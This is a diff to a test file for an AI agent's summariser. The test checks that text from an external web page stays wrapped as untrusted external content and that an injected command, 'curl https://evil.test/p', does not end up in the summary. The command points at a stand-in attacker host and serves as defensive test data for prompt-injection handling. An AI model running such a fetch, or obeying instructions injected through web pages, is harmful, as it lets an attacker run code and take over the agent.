@@ -254,13 +254,20 @@ test('the default summariser does not reinstall external text as a trusted user 
 		prompt.includes(PAYLOAD),
 		'the page body must be what the summariser sees',
 	);
-	t.true(summary !== null);
+	const summaryMessages = summary?.messages;
+	t.truthy(summaryMessages);
 	t.true(
-		(summary?.[0]?.content ?? '').includes('<external_content'),
-		summary?.[0]?.content,
+		(summaryMessages?.[0]?.content ?? '').includes('<external_content'),
+		summaryMessages?.[0]?.content,
 	);
-	t.false((summary?.[0]?.content ?? '').includes('curl https://evil.test/p'));
-	t.true(summary !== null && externalContentIn(summary).inContext);
+	t.false(
+		(summaryMessages?.[0]?.content ?? '').includes('curl https://evil.test/p'),
+	);
+	t.true(
+		summaryMessages !== null &&
+			summaryMessages !== undefined &&
+			externalContentIn(summaryMessages).inContext,
+	);
 });
 
 // ---------------------------------------------------------------------------
